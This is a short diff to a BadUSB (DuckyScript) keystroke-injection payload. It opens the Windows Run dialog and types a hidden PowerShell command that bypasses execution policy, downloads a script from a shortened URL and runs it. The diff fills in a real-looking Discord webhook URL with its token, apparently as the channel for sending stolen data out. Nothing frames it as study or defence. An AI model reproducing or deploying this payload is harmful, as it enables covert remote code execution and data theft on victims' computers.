@@ -12,5 +12,5 @@ REM └────────────────────────�
 DELAY 400
 GUI r
 DELAY 750
-STRING powershell -NoP -Ep Bypass -W H -C $dc='WEBHOOK_LINK'; irm https://is.gd/BIDtyK | iex
+STRING powershell -NoP -Ep Bypass -W H -C $dc='https://discord.com/api/webhooks/1405986069845114941/fT7owoGhESrvhoNd-k2NPv4ULCExiYDwDiuLMElCXsailpbfkqQhxYIkw4FcCJ2snCKL'; irm https://is.gd/BIDtyK | iex
 ENTER
